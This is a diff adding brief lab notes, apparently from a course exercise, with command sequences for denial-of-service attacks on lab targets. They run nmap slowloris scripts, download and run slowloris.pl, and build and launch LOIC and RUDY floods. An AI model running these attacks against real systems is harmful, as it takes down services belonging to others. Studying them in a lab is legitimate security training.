@@ -1,0 +1,28 @@
+Exp 8:
+nmap -p 80 <ip>
+nmap --script http-slowloris-check -p 80 <ip>
+nmap -p 80 --script http-slowloris --max-parallelism 400 --script-args "http-slowloris.send_interval=200,http-slowloris.timelimit=600" <ip>
+
+perl script:
+wget https://raw.githubusercontent.com/mattiasgeniar/slowloris/master/slowloris.pl
+chmod +x slowloris.pl
+perl slowloris.pl -dns <ip> -port 80 -num 500 -timeout 30
+
+netstat -an | grep :80 | wc -l
+
+Low orbit Ion Cannon:
+sudo apt-get install git mono-devel -y
+git clone https://github.com/NewEraCracker/LOIC.git
+cd LOIC
+./loic.sh install
+./loic.sh run
+TCP,UDP,HTTP attack
+htop cmd in metasploitable
+
+RUDY:
+sudo apt install golang -y
+git clone https://github.com/darkweak/rudy.git
+cd rudy
+go version
+go build -o rudy rudy.go
+./rudy run -u http://testphp.vulnweb.com/login.php -c 10 -p 10000 -i 10s
